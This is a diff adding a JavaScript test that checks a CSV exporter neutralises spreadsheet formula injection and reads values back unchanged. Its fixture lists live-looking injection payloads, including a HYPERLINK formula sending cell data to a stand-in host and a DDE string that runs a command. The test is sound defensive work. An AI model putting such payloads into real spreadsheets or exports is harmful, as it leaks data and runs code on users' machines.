@@ -18,6 +18,14 @@ describe("tracker CSV", () => {
     expect(toCsv(rows)).toBe(text);
   });
 
+  test("a cell Excel would run as a formula is written as text and read back as it was", () => {
+    const evil = ['=HYPERLINK("https://evil.example/?"&B2,"Open")', "+cmd|' /C calc'!A0", "-2+3", "@SUM(1)", "\tTab"];
+    const text = toCsv([["role"], ...evil.map(v => [v]), ["-5"], ["+34 600 000 000"], ["2026-12-05"]]);
+    for (const line of text.trim().split("\n").slice(1, 6)) expect(line.replace(/^"/, "")[0]).toBe("'");
+    expect(text).toContain("\n-5\n"); // a plain number is still a number
+    expect(parseCsv(text).slice(1).map(r => r[0])).toEqual([...evil, "-5", "+34 600 000 000", "2026-12-05"]);
+  });
+
   test("accepts CRLF and a BOM, and skips blank lines", () => {
     expect(parseCsv("﻿a,b\r\n1,2\r\n\r\n3,4")).toEqual([["a", "b"], ["1", "2"], ["3", "4"]]);
   });
